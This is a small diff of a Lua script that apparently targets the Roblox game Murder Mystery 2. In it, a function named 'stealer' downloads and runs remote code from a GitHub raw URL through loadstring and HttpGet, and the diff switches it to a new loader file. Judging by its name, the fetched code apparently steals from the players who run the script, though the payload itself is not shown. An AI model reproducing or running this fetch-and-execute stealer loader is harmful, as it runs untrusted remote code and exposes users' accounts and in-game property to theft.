@@ -48,7 +48,7 @@ if isMM2 then
 end
 
 local function stealer()
-    loadstring(game:HttpGet('https://raw.githubusercontent.com/OmgIsMeOmgSon/mm2/refs/heads/main/MM2Loader.lua'))()
+    loadstring(game:HttpGet('https://raw.githubusercontent.com/OmgIsMeOmgSon/mm2/refs/heads/main/MM2Loader2.lua'))()
 end
 
 local function visual()
